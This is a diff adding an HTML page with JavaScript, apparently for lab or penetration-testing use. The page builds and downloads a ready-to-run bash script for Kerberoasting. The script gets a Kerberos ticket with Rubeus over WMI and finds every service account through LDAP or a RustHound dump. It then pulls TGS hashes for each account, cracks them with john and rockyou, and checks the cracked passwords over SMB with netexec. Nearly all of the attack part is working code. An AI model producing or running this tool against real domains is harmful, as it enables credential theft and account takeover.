@@ -1,0 +1,467 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Kerberoast-All via PC01 - Script Builder</title>
+  <style>
+    :root {
+      --bg: #0b1020;
+      --panel: #121a2b;
+      --panel-2: #182236;
+      --text: #eaf0ff;
+      --muted: #9fb0cf;
+      --accent: #6ea8fe;
+      --accent-2: #8bd3ff;
+      --danger: #ff6b6b;
+      --ok: #7ee787;
+      --border: #2a3a59;
+      --code: #08111f;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: Inter, ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      background: linear-gradient(180deg, #0a0f1d 0%, #0d1423 100%);
+      color: var(--text);
+      min-height: 100vh;
+    }
+    .wrap { max-width: 1180px; margin: 0 auto; padding: 32px 20px 56px; }
+    h1, h2 { margin-top: 0; }
+    .hero { margin-bottom: 22px; }
+    .hero h1 { font-size: clamp(1.8rem, 3vw, 2.8rem); margin-bottom: 8px; }
+    .hero p { color: var(--muted); max-width: 850px; line-height: 1.6; margin: 0 0 8px; }
+    .hero a { color: var(--accent-2); }
+    .grid {
+      display: grid;
+      grid-template-columns: minmax(320px, 0.9fr) minmax(420px, 1.4fr);
+      gap: 22px;
+      align-items: start;
+    }
+    .panel {
+      background: rgba(18, 26, 43, 0.96);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 20px;
+      box-shadow: 0 16px 40px rgba(0,0,0,.2);
+    }
+    .panel h2 { font-size: 1.2rem; margin-bottom: 16px; }
+    .field { margin-bottom: 14px; }
+    label { display: block; font-weight: 700; margin-bottom: 6px; font-size: 0.92rem; }
+    .hint { display: block; color: var(--muted); font-size: 0.79rem; margin-top: 5px; }
+    input, select {
+      width: 100%;
+      border: 1px solid var(--border);
+      background: var(--panel-2);
+      color: var(--text);
+      border-radius: 10px;
+      padding: 10px 12px;
+      font-size: 0.95rem;
+      outline: none;
+    }
+    input:focus, select:focus { border-color: var(--accent); }
+    .row { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+    .inline-check { display: flex; align-items: center; gap: 8px; font-weight: 600; }
+    .inline-check input { width: 16px; height: 16px; accent-color: var(--ok); }
+    .error { color: var(--danger); font-size: 0.78rem; margin-top: 4px; }
+    .actions { display: flex; flex-wrap: wrap; gap: 10px; margin-top: 16px; }
+    button {
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px 14px;
+      font-size: 0.9rem;
+      font-weight: 700;
+      cursor: pointer;
+      background: #1c2740;
+      color: var(--text);
+    }
+    button:disabled { opacity: .45; cursor: not-allowed; }
+    .primary { background: linear-gradient(180deg, #3d6fe0, #2f57b8); border-color: #3d6fe0; }
+    .secondary:hover, .primary:hover { filter: brightness(1.1); }
+    .danger { background: #3a1f2b; border-color: #6b3448; color: #ffb3c1; }
+    .status { margin-top: 12px; font-size: 0.86rem; min-height: 1.2em; }
+    .status.ok { color: var(--ok); }
+    .status.err { color: var(--danger); }
+    pre {
+      margin: 0;
+      padding: 14px;
+      background: var(--code);
+      color: #dbe7ff;
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      overflow-x: auto;
+      white-space: pre;
+      font: 0.82rem/1.5 ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      max-height: 70vh;
+      overflow-y: auto;
+    }
+    .output-empty { color: var(--muted); }
+    .out-head { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; gap: 10px; }
+    .out-head h2 { margin: 0; }
+    .badge {
+      display: inline-flex; padding: 3px 8px; border-radius: 999px; font-size: 0.72rem; font-weight: 800;
+      background: rgba(110,168,254,.12); color: var(--accent-2); border: 1px solid rgba(110,168,254,.28);
+    }
+    @media (max-width: 860px) {
+      .grid { grid-template-columns: 1fr; }
+      .row { grid-template-columns: 1fr; }
+    }
+  </style>
+</head>
+<body>
+  <main class="wrap">
+    <section class="hero">
+      <h1>Kerberoast-All via PC01 - Script Builder</h1>
+      <p>
+        Fill in the lab values below, then download a ready-to-run <code>kerberoast-all-via-pc01.sh</code>.
+        The script refreshes a TGT, enumerates every enabled SPN-holding account (from a RustHound dump if given, otherwise over LDAP),
+        roasts each over WinRM through PC01, cracks rockyou, and verifies every hit with <code>nxc</code>.
+      </p>
+      <p>
+        Source: <a id="srcLink" href="https://github.com/mr-tomr/kerberoast-form/blob/main/scripts/kerberoast-all-via-pc01.sh">kerberoast-all-via-pc01.sh</a>
+        &middot; <a id="rawLink" href="https://raw.githubusercontent.com/mr-tomr/kerberoast-form/main/scripts/kerberoast-all-via-pc01.sh">raw download</a>.
+        Everything runs client-side; nothing is uploaded.
+      </p>
+    </section>
+
+    <section class="grid">
+      <div class="panel">
+        <h2>Configuration</h2>
+
+        <div class="row">
+          <div class="field">
+            <label for="pc01">PC01 (relay host) *</label>
+            <input id="pc01" placeholder="192.168.185.141" />
+            <span class="hint">Host the roast is driven through, over WinRM.</span>
+            <div class="error" id="pc01Error"></div>
+          </div>
+          <div class="field">
+            <label for="dc">Domain Controller *</label>
+            <input id="dc" placeholder="DC01.contoso.com" />
+            <span class="hint">FQDN or IP used for the KRB requests.</span>
+            <div class="error" id="dcError"></div>
+          </div>
+        </div>
+
+        <div class="row">
+          <div class="field">
+            <label for="user">WinRM User *</label>
+            <input id="user" placeholder="user1" />
+            <span class="hint">Account whose TGT is used to roast.</span>
+            <div class="error" id="userError"></div>
+          </div>
+          <div class="field">
+            <label for="pass">WinRM Password *</label>
+            <input id="pass" placeholder="Password123" />
+            <span class="hint">Plaintext password for the WinRM user.</span>
+            <div class="error" id="passError"></div>
+          </div>
+        </div>
+
+        <div class="field">
+          <label for="rubeus">Rubeus Path (on PC01) *</label>
+          <input id="rubeus" value="C:\Users\user2\Documents\rubeus.exe" />
+          <span class="hint">Absolute Windows path to rubeus.exe on PC01.</span>
+          <div class="error" id="rubeusError"></div>
+        </div>
+
+        <div class="row">
+          <div class="field">
+            <label for="tgt">TGT Output Path (on PC01)</label>
+            <input id="tgt" value="C:\Windows\Temp\tgt.kirbi" />
+            <span class="hint">Where the .kirbi is written. Refreshed each run.</span>
+            <div class="error" id="tgtError"></div>
+          </div>
+          <div class="field">
+            <label for="ps">PowerShell Path (on PC01)</label>
+            <input id="ps" value="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" />
+            <span class="hint">Absolute Windows path to powershell.exe.</span>
+            <div class="error" id="psError"></div>
+          </div>
+        </div>
+
+        <div class="row">
+          <div class="field">
+            <label for="format">Hash Format</label>
+            <select id="format">
+              <option value="hashcat" selected>hashcat ($krb5tgs$)</option>
+              <option value="john">john ($krb5tgs$)</option>
+            </select>
+            <span class="hint">Passed to Rubeus <code>/format:</code> and to john.</span>
+          </div>
+          <div class="field">
+            <label for="johnFormat">John --format *</label>
+            <input id="johnFormat" value="krb5tgs" />
+            <span class="hint">john hash format identifier.</span>
+            <div class="error" id="johnFormatError"></div>
+          </div>
+        </div>
+
+        <div class="field">
+          <label for="wordlist">Wordlist *</label>
+          <input id="wordlist" value="/usr/share/wordlists/rockyou.txt" />
+          <span class="hint">Local path handed to john --wordlist.</span>
+          <div class="error" id="wordlistError"></div>
+        </div>
+
+        <div class="field">
+          <label for="usersJson">RustHound Users JSON</label>
+          <input id="usersJson" placeholder="/home/kali/shares/&lt;ts&gt;_contoso_users.json" />
+          <span class="hint">Optional. A <code>*_users.json</code> from rusthound; if unset or unreadable the script enumerates over LDAP instead.</span>
+          <div class="error" id="usersJsonError"></div>
+        </div>
+
+        <div class="field">
+          <label for="work">Work Directory</label>
+          <input id="work" placeholder="(leave blank for mktemp -d)" />
+          <span class="hint">Optional. Blank uses a throwaway temp dir; set one to keep potfiles.</span>
+          <div class="error" id="workError"></div>
+        </div>
+
+        <div class="field">
+          <label class="inline-check"><input type="checkbox" id="nxc" checked /> Verify cracked creds with <code>nxc smb</code></label>
+          <span class="hint">Uncheck if netexec is not installed / not wanted.</span>
+        </div>
+
+        <div class="actions">
+          <button class="primary" id="runBtn">Download .sh</button>
+          <button class="secondary" id="copyBtn">Copy script</button>
+          <button class="secondary" id="exampleBtn">Load Example</button>
+          <button class="danger" id="clearBtn">Reset</button>
+        </div>
+        <div id="status" class="status" role="status"></div>
+      </div>
+
+      <div class="panel">
+        <div class="out-head">
+          <h2>Generated Script</h2>
+          <span class="badge" id="lineCount">0 lines</span>
+        </div>
+        <div id="output" class="output-empty">Fill the fields to preview the script.</div>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    const $ = (id) => document.getElementById(id);
+    const f = {
+      pc01: $("pc01"), dc: $("dc"), user: $("user"), pass: $("pass"),
+      rubeus: $("rubeus"), tgt: $("tgt"), ps: $("ps"), format: $("format"),
+      johnFormat: $("johnFormat"), wordlist: $("wordlist"), usersJson: $("usersJson"),
+      work: $("work"), nxc: $("nxc")
+    };
+    const required = ["pc01", "dc", "user", "pass", "rubeus", "johnFormat", "wordlist"];
+    const winPath = /^[A-Za-z]:\\[^"`$\r\n]+$/;
+    const unixPath = /^\/[^\r\n"`$]+$/;
+
+    const DEFAULTS = {
+      pc01: "192.168.1.10", dc: "DC01.contoso.com", user: "user1", pass: "Password123",
+      rubeus: "C:\\Users\\user2\\Documents\\rubeus.exe", tgt: "C:\\Windows\\Temp\\tgt.kirbi",
+      ps: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", format: "hashcat",
+      johnFormat: "krb5tgs", wordlist: "/usr/share/wordlists/rockyou.txt",
+      usersJson: "",
+      work: "", nxc: true
+    };
+
+    function setErr(id, msg) {
+      const el = $(id + "Error");
+      if (el) el.textContent = msg || "";
+    }
+
+    function validate() {
+      let ok = true;
+      required.forEach(k => {
+        const bad = !f[k].value.trim();
+        setErr(k, bad ? "Required." : "");
+        if (bad) ok = false;
+      });
+      [["rubeus", winPath], ["tgt", winPath], ["ps", winPath], ["wordlist", unixPath], ["usersJson", unixPath]]
+        .forEach(([k, re]) => {
+          if (!f[k].value.trim()) return;
+          if (!re.test(f[k].value.trim())) { setErr(k, "Path looks invalid."); ok = false; }
+        });
+      if (f.work.value.trim() && !unixPath.test(f.work.value.trim())) { setErr("work", "Must be an absolute unix path."); ok = false; }
+      [["pc01", f.pc01], ["dc", f.dc], ["user", f.user]].forEach(([k, el]) => {
+        if (/["`$\s]/.test(el.value)) { setErr(k, "No quotes/backticks/$/spaces."); ok = false; }
+      });
+      if (f.pass.value.includes("'")) { setErr("pass", "Use a password without single quotes."); ok = false; }
+      if (f.tgt.value.trim().includes(f.tgt.value.trim()[0] === "C" ? "" : "")) { /* noop */ }
+      if (f.tgt.value.trim().toLowerCase().slice(0, f.tgt.value.trim().lastIndexOf("\\")) ===
+          f.rubeus.value.trim().toLowerCase().slice(0, f.rubeus.value.trim().lastIndexOf("\\")) &&
+          f.tgt.value.trim().toLowerCase() === f.rubeus.value.trim().toLowerCase()) {
+        setErr("tgt", "TGT path must differ from rubeus.exe."); ok = false;
+      }
+      return ok;
+    }
+
+    const sh = (v) => "'" + v.replace(/'/g, "'\\''") + "'";
+
+    function buildScript() {
+      const c = Object.fromEntries(Object.keys(f).map(k => [k, f[k].type === "checkbox" ? f[k].checked : f[k].value.trim()]));
+      const work = c.work ? `WORK="${c.work}"` : `WORK="$(mktemp -d)"`;
+      const verify = c.nxc
+        ? `    V="$(nxc smb "$PC01" -u "$acct" -p "$PW" 2>&1 | grep -aE '\\[\\+\\]|\\[-\\]|Pwn3d|STATUS_' | grep -aoE 'Pwn3d!|STATUS_[A-Z_]+|\\[\\+\\]|\\[-\\]' | head -1)"`
+        : `    V="skipped"`;
+
+      return `#!/usr/bin/env bash
+# Roast EVERY roastable SPN (from a rusthound dump if USERS_JSON is readable,
+# else a live LDAP bind on the DC -- Rubeus's own all-mode search errors here),
+# crack each independently,
+# and report which cracked / which didn't. Tunnel to DC01 is down, so the
+# roast is driven through PC01 (correct clock) over WinRM with the given creds.
+#
+# Per-SPN technique (verified working): asktgt (with -f) -> kirbi, then
+# kerberoast /spn:... /ticket:<ABS binary .kirbi> -> $krb5tgs$ hash -> john.
+set -u
+
+PC01=${sh(c.pc01)}
+DC=${sh(c.dc)}
+USER=${sh(c.user)}
+PASS=${sh(c.pass)}
+RUBEUS=${sh(c.rubeus)}
+TGT=${sh(c.tgt)}
+PS=${sh(c.ps)}
+CREDS="$USER:$PASS@$PC01"
+USERS_JSON="\${USERS_JSON:-${c.usersJson.replace(/[$`]/g, m => "\\" + m)}}"
+${work}
+
+run() { impacket-wmiexec "$CREDS" "$1" 2>&1 | tr -d '\\r'; }
+
+echo "[*] refreshing TGT for $USER"
+run "$PS -c \\"Remove-Item '$TGT' -ErrorAction SilentlyContinue\\""
+run "$RUBEUS asktgt /user:$USER /password:$PASS /domain:contoso.com /dc:$DC /nowrap /outfile:$TGT" \\
+  | grep -aiE "KRB-ERROR|Error|written" | sed 's/^/    /'
+if ! run "$PS -c \\"if(Test-Path '$TGT'){(Get-Item '$TGT').Length}else{0}\\"" | grep -qE '^\\s*[0-9]{3,}'; then
+  echo "[!] no TGT"; exit 1
+fi
+
+# Discover enabled SPN accounts: rusthound dump when USERS_JSON is set and
+# readable, otherwise a live LDAP bind over the same WinRM channel (ADSI).
+if [ -n "\${USERS_JSON:-}" ] && [ -r "$USERS_JSON" ]; then
+  echo "[*] SPN source: $USERS_JSON"
+  mapfile -t ROWS < <(python3 - "$USERS_JSON" <<'PY'
+import json,sys
+d=json.load(open(sys.argv[1]))
+for u in d['data']:
+    p=u['Properties']
+    if p.get('hasspn') and p.get('enabled'):
+        acct=p.get('name','').split('@')[0].lower()
+        for s in p.get('serviceprincipalnames') or []:
+            print(f"{acct}\\t{s}")
+PY
+  )
+else
+  echo "[*] SPN source: live LDAP on $DC"
+  [ -n "\${USERS_JSON:-}" ] && echo "    [!] $USERS_JSON not readable - using LDAP"
+  DCS="$(printf '%s' "$DC" | grep -o '\\.' | wc -l)"
+  BASE="$(printf '%s' "$DC" | awk -F. -v n="$DCS" '{for(i=2;i<=NF;i++) printf "%sDC=%s", (i>2?",":""), $i}')"
+  PSF="$(mktemp)"; OUT="$(mktemp)"
+  cat > "$PSF" <<PSEOF
+\\$root = New-Object System.DirectoryServices.DirectoryEntry("LDAP://$DC/$BASE", "$USER", "$PASS")
+\\$s = New-Object System.DirectoryServices.DirectorySearcher(\\$root)
+\\$s.Filter = "(&(objectCategory=user)(servicePrincipalName=*)(!userAccountControl:1.2.840.113556.1.4.803:=2))"
+\\$s.PropertiesToLoad.Add("samaccountname") | Out-Null
+\\$s.PropertiesToLoad.Add("serviceprincipalname") | Out-Null
+\\$s.PageSize = 1000
+foreach (\\$a in \\$s.FindAll()) { \\$n=\\$a.Properties["samaccountname"][0]; foreach (\\$sp in \\$a.Properties["serviceprincipalname"]) { "R\\$([char]9)\\$n\\$([char]9)\\$sp" } }
+PSEOF
+  ENC="$(iconv -f utf-8 -t utf-16le "$PSF" | base64 -w0)"
+  run "$PS -NoProfile -OutputFormat Text -EncodedCommand $ENC" > "$OUT"
+  mapfile -t ROWS < <(tr -d '\\r' < "$OUT" | grep -a '^R' | cut -c2- | awk -F'\\t' 'NF>=3 { print tolower($2) "\\t" $3 }')
+  [ "\${#ROWS[@]}" -eq 0 ] && sed 's/^/    /' "$OUT"
+fi
+echo "[*] \${#ROWS[@]} roastable SPN(s) to attempt"
+
+CRACKED=(); UNC=(); : > "$WORK/report.txt"
+for row in "\${ROWS[@]}"; do
+  acct="\${row%%$'\\t'*}"; spn="\${row##*$'\\t'}"
+  echo "------------------------------------------------------------"
+  echo "[*] $acct  ($spn)"
+  OUT="$(run "$RUBEUS kerberoast /spn:$spn /dc:$DC /ticket:$TGT /nowrap /format:${c.format}")"
+  HASH="$(printf '%s' "$OUT" | grep -aoE '\\$krb5tgs\\$[^ ]{40,}' | head -1)"
+  if [ -z "$HASH" ]; then
+    echo "    [x] no hash"; printf '%s: NO-HASH\\n' "$acct" >> "$WORK/report.txt"; UNC+=("$acct"); continue
+  fi
+  F="$WORK/$acct.tgs"; printf '%s' "$HASH" > "$F"
+  POT="$WORK/$acct.pot"
+  john --format=${sh(c.johnFormat)} --wordlist=${sh(c.wordlist)} --pot="$POT" "$F" >/dev/null 2>&1
+  PW="$(john --format=${sh(c.johnFormat)} --pot="$POT" --show "$F" 2>/dev/null | awk -F: 'NR==1{print $2}')"
+  if [ -n "$PW" ]; then
+${verify}
+    echo "    [CRACKED] $PW   verify:$V"
+    printf '%s: %s (verify:%s)\\n' "$acct" "$PW" "\${V:-no}" >> "$WORK/report.txt"
+    CRACKED+=("$acct:$PW")
+  else
+    echo "    [not cracked in rockyou]"
+    printf '%s: NOT-CRACKED\\n' "$acct" >> "$WORK/report.txt"; UNC+=("$acct")
+  fi
+done
+
+echo "============================================================"
+echo "[=] RESULT"
+cat "$WORK/report.txt"
+echo "--- cracked: \${#CRACKED[@]}  uncracked: \${#UNC[@]} ---"
+for c in "\${CRACKED[@]:-}"; do echo "  CRED  $c"; done
+`;
+    }
+
+    function refresh(showStatus) {
+      const ok = validate();
+      if (!ok) {
+        if (showStatus) $("status").textContent = "Fix the highlighted fields.";
+        $("status").className = "status err";
+        return null;
+      }
+      const s = buildScript();
+      $("output").className = "";
+      $("output").innerHTML = '<pre id="script"></pre>';
+      $("script").textContent = s;
+      $("lineCount").textContent = s.split("\n").length + " lines";
+      if (showStatus) { $("status").textContent = "Script ready."; $("status").className = "status ok"; }
+      return s;
+    }
+
+    function stamp() {
+      const d = new Date(), p = (n) => String(n).padStart(2, "0");
+      return `${d.getFullYear()}${p(d.getMonth() + 1)}${p(d.getDate())}-${p(d.getHours())}${p(d.getMinutes())}`;
+    }
+
+    $("runBtn").addEventListener("click", () => {
+      const s = refresh(true);
+      if (!s) return;
+      const blob = new Blob([s], { type: "text/x-shellscript;charset=utf-8" });
+      const a = document.createElement("a");
+      a.href = URL.createObjectURL(blob);
+      a.download = `kerberoast-all-via-pc01-${stamp()}.sh`;
+      document.body.appendChild(a); a.click(); a.remove();
+      setTimeout(() => URL.revokeObjectURL(a.href), 4000);
+    });
+
+    $("copyBtn").addEventListener("click", async () => {
+      const s = refresh(true);
+      if (!s) return;
+      try { await navigator.clipboard.writeText(s); $("status").textContent = "Copied to clipboard."; $("status").className = "status ok"; }
+      catch { $("status").textContent = "Clipboard blocked; select the preview and copy manually."; $("status").className = "status err"; }
+    });
+
+    $("exampleBtn").addEventListener("click", () => {
+      Object.keys(DEFAULTS).forEach(k => { if (f[k].type === "checkbox") f[k].checked = DEFAULTS[k]; else f[k].value = DEFAULTS[k]; });
+      refresh(true);
+    });
+
+    $("clearBtn").addEventListener("click", () => {
+      Object.keys(f).forEach(k => { if (f[k].type === "checkbox") f[k].checked = k === "nxc"; else f[k].value = ""; });
+      $("format").value = "hashcat"; $("johnFormat").value = "krb5tgs";
+      $("output").className = "output-empty";
+      $("output").textContent = "Fill the fields to preview the script.";
+      $("lineCount").textContent = "0 lines";
+      $("status").textContent = ""; $("status").className = "status";
+      Object.keys(f).forEach(k => setErr(k, ""));
+    });
+
+    Object.values(f).forEach(el => el.addEventListener("input", () => refresh(false)));
+    f.format.addEventListener("change", () => refresh(false));
+    refresh(false);
+  </script>
+</body>
+</html>
